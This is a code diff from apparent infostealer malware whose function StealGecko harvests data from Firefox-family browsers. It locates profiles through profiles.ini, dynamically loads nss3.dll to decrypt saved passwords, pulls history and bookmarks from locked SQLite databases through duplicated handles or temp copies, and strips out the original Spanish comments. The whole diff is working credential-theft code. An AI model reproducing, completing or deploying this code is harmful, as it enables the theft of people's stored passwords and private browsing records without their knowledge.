@@ -1,4 +1,4 @@
-#include "gecko.h"
+﻿#include "gecko.h"
 #include "minidb.h"
 #include "minijson.h"
 #include "fhandle.h"
@@ -78,7 +78,7 @@ static std::wstring ExeDirOf(const std::wstring& exe) {
     return out;
 }
 
-// ---- NSS (carga dinamica, sin link) ----
+
 struct SECItem {
     int type;
     unsigned char* data;
@@ -95,8 +95,8 @@ struct NssCtx {
 
 static bool LoadNss(const std::wstring& dll, NssCtx& c) {
     c = NssCtx();
-    // nss3.dll arrastra mozglue/softokn/etc. de su propio dir: hay que ponerlo
-    // en la ruta de busqueda o LoadLibrary falla con 126.
+
+
     size_t k = dll.find_last_of(L"\\/");
     if (k != std::wstring::npos) SetDllDirectoryW(dll.substr(0, k).c_str());
     HMODULE h = LoadLibraryW(dll.c_str());
@@ -182,7 +182,7 @@ static bool NssDecrypt(NssCtx& nss, const std::vector<uint8_t>& enc, std::string
     return !out.empty();
 }
 
-// ---- SQLite (copia o lectura con handle duplicado) ----
+
 static bool OpenGeckoDb(const std::string& db, const std::vector<DWORD>& pids, MiniDb& d) {
     if (d.open(db)) return true;
     if (pids.empty()) return false;
@@ -271,7 +271,7 @@ static void ExtractGeckoHistory(const std::string& prof, const std::vector<DWORD
         out += "\n";
         n++;
     }
-    // Bookmarks: moz_bookmarks(type=1) -> fk(moz_places.id)
+
     std::vector<std::vector<Cell>> bms;
     if (d.select("moz_bookmarks", {"fk", "title", "parent"}, bms)) {
         std::vector<std::vector<Cell>> pls;
@@ -338,10 +338,10 @@ static void ExtractGeckoPasswords(const std::string& prof, NssCtx& nss,
     }
 }
 
-// ---- Descubrimiento ----
+
 struct GeckoApp {
     const char* name;
-    const char* base;  // bajo %APPDATA% (con \\ como separador)
+    const char* base;
     const char* ini;
     const char* exe;
 };
@@ -362,7 +362,7 @@ static std::string Trim(std::string s) {
     return s.substr(i);
 }
 
-// Parsea profiles.ini: secciones [ProfileN] con Path= + IsRelative=
+
 static void GeckoProfiles(const std::string& appBase, const std::string& ini,
                           std::vector<std::string>& out) {
     std::string f = appBase + "\\" + ini;
@@ -437,7 +437,7 @@ void StealGecko(BrowserOut& o) {
     }
     if (found.empty()) return;
 
-    // Un NSS por exe (la dll se comparte entre perfiles del mismo navegador)
+
     std::map<std::string, NssCtx> nssByExe;
     std::map<std::string, std::wstring> dllByExe;
     for (auto& f : found) {
@@ -466,7 +466,7 @@ void StealGecko(BrowserOut& o) {
         it.nauto += n0;
         auto nit = nssByExe.find(f.exe);
         if (nit != nssByExe.end()) {
-            // init directo; fallback a copias en TEMP si el perfil esta bloqueado
+
             bool inited = (nit->second.Init(f.path.c_str()) == 0);
             std::wstring tmp;
             if (!inited && CopyToTempProfile(f.path, tmp)) {
